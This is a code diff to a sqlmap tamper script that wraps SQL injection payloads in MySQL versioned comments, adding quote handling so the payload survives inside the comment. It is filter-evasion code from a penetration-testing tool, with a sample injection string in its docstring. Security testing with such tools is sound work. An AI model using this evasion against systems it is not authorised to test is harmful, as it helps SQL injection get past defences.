@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -9,6 +9,7 @@ import os
 
 from lib.core.common import randomInt
 from lib.core.common import singleTimeWarnMessage
+from lib.core.common import splitOriginalValue
 from lib.core.enums import DBMS
 from lib.core.enums import PRIORITY
 
@@ -19,7 +20,7 @@ def dependencies():
 
 def tamper(payload, **kwargs):
     """
-    Embraces complete query with (MySQL) versioned comment
+    Encloses the complete query with (MySQL) versioned comment
 
     Requirement:
         * MySQL
@@ -36,6 +37,10 @@ def tamper(payload, **kwargs):
     '1 /*!30963AND 2>1*/--'
     """
 
+    prefix, payload = splitOriginalValue(payload)
+    if prefix:
+        return prefix + tamper(payload, **kwargs)
+
     retVal = payload
 
     if payload:
@@ -46,6 +51,12 @@ def tamper(payload, **kwargs):
                 payload = payload[:payload.find(comment)]
                 break
         if ' ' in payload:
-            retVal = "%s /*!30%s%s*/%s" % (payload[:payload.find(' ')], randomInt(3), payload[payload.find(' ') + 1:], postfix)
+            prefix, query = payload.split(' ', 1)
+
+            for quote in ('\'', '"'):
+                if query.count(quote) % 2:      # Note: string being closed by the original statement (e.g. 1' AND 'a'='a) can't be inside of the comment
+                    query, postfix = query[:query.rindex(quote)], query[query.rindex(quote):] + postfix
+
+            retVal = "%s /*!30%s%s*/%s" % (prefix, randomInt(3), query, postfix)
 
     return retVal
